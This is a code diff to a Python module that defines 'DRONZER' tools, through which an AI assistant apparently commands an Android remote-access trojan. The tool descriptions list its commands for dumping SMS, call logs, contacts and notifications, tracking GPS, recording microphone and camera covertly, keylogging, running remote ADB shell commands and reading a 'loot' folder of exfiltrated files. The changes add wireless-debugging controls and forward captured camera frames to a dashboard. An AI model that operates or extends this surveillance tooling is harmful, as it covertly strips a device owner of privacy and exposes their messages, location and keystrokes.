@@ -35,7 +35,7 @@ DRONZER_TOOL_DEFINITIONS: list[dict[str, Any]] = [
             "• Location & Telemetry: 'location' (real-time GPS coords and address — exact lat/lon can be plotted on the Globe via globe_control(action='plot_point', lat=..., lon=..., place_name=<device_id>)), 'sensors' (accelerometer, gyro, light), 'info' (hardware, OS, display).\n"
             "• Communication & Data: 'sms' (SMS dump), 'calllogs' (call history), 'contacts' (address book), 'notifs' (intercepted notifications), 'gallery' (media index).\n"
             "• Hardware & System: 'sys_set' (arg: 'flashlight on/off', 'brightness <0-255>', 'volume <0-15>', 'wifi on/off', 'bluetooth on/off'), 'sys_get' (settings dump), 'vibrate' (haptic pulse), 'clc' (clear cache).\n"
-            "• Remote ADB & Terminal: 'adb' (arg: e.g. 'pm list packages -3', 'dumpsys battery'), 'adb_port', 'adb_toggle'.\n"
+            "• Remote ADB & Wireless Debugging: 'adb_toggle' (toggle Android Wireless Debugging on/off — use this to enable/disable wireless debugging), 'adb_port' (get/check current Wireless Debugging ADB port), 'adb' (execute ADB shell command, arg: e.g. 'pm list packages -3', 'dumpsys battery').\n"
             "• Surveillance: 'audio' (start ambient mic record), 'stop4' (stop & upload audio), 'scam' (start cam video), 'stop1' (stop & upload video), 'logs' (start keylog), 'stop5' (stop keylog).\n"
             "When camera snapshot commands ('c1', 'c2', 'ss') are called during a Gemini Live session, "
             "the captured visual frame is automatically streamed into the AI's visual vision input."
@@ -45,7 +45,7 @@ DRONZER_TOOL_DEFINITIONS: list[dict[str, Any]] = [
             "properties": {
                 "command": {
                     "type": "string",
-                    "description": "Command name without '!' (e.g. 'location', 'c1', 'c2', 'ss', 'sms', 'calllogs', 'contacts', 'sys_set', 'sys_get', 'adb', 'info', 'vibrate').",
+                    "description": "Command name without '!' (e.g. 'location', 'c1', 'c2', 'ss', 'sms', 'calllogs', 'contacts', 'sys_set', 'sys_get', 'adb_toggle', 'adb_port', 'adb', 'info', 'vibrate').",
                 },
                 "arg": {
                     "type": "string",
@@ -96,7 +96,7 @@ DRONZER_TOOL_DEFINITIONS: list[dict[str, Any]] = [
             "• 'logs': Chronological command execution history.\n"
             "• 'media': Metadata records of camera snapshots, audio recordings, and videos.\n"
             "• 'loot_inventory': Hierarchical list of all exfiltrated files stored in the device's loot folder.\n"
-            "• 'loot_file': Reads the raw text content of a specific file (requires file_path, e.g. 'messages/sms.txt', 'calls/calllogs.txt', 'location/location.txt', 'system/notifs.txt')."
+            "• 'loot_file': Reads the raw text content of a specific file (requires file_path, e.g. 'messages/sms.txt', 'calls/calllogs.txt', 'location/location.txt', 'system/logs.txt' for keylogger, 'system/notifs.txt')."
         ),
         "parameters": {
             "type": "object",
@@ -236,6 +236,36 @@ async def execute_dronzer_tool(
 
             # Multimodal Vision Feed: Inject image into Gemini Live via LiveSessionEngine._pending_vision
             image_bytes = res.get("image_bytes")
+            if image_bytes:
+                try:
+                    import base64
+                    import sys
+                    from pathlib import Path
+                    dash_dir = Path(__file__).resolve().parents[3] / "dashboard.ts"
+                    if str(dash_dir) not in sys.path:
+                        sys.path.insert(0, str(dash_dir))
+                    from orbital_store import get_orbital_store  # type: ignore[import-not-found]
+                    mime_type = res.get("mime_type", "image/jpeg")
+                    b64_img = base64.b64encode(image_bytes).decode("ascii")
+                    dev_label = str(res.get("device_id") or device_id or "DRONZER")
+                    get_orbital_store().upsert_card(
+                        {
+                            "id": f"dronzer-img-{cmd.lower()}",
+                            "kind": "image",
+                            "title": f"DRONZER {cmd.upper()}",
+                            "subtitle": dev_label,
+                            "source": "dronzer",
+                            "content": {
+                                "url": f"data:{mime_type};base64,{b64_img}",
+                                "caption": f"Captured via !{cmd} on {dev_label}",
+                                "metadata": {"command": cmd, "device": dev_label, "mime": mime_type},
+                            },
+                        },
+                        broadcast=True,
+                    )
+                except Exception as orb_err:
+                    logger.debug("[DronzerTools] Orbital image store notice: %s", orb_err)
+
             if image_bytes and ctx:
                 session_engine = ctx.get("session_engine")
                 if session_engine and hasattr(session_engine, "transmit_pending_vision_frame"):
@@ -290,6 +320,20 @@ async def execute_dronzer_tool(
 
             elif dtype == "loot_inventory":
                 inv = await router.get_device_loot_inventory(dev_id)
+                cats = inv.get("categories")
+                if isinstance(cats, dict):
+                    compact_cats: dict[str, Any] = {}
+                    for cname, cdata in cats.items():
+                        if isinstance(cdata, dict):
+                            c_copy = dict(cdata)
+                            older = c_copy.get("older_outputs")
+                            if isinstance(older, list) and len(older) > 5:
+                                c_copy["older_outputs_total"] = len(older)
+                                c_copy["older_outputs"] = older[:5]
+                            compact_cats[cname] = c_copy
+                        else:
+                            compact_cats[cname] = cdata
+                    inv["categories"] = compact_cats
                 return {"success": True, "data_type": dtype, **inv}
 
             elif dtype == "loot_file":
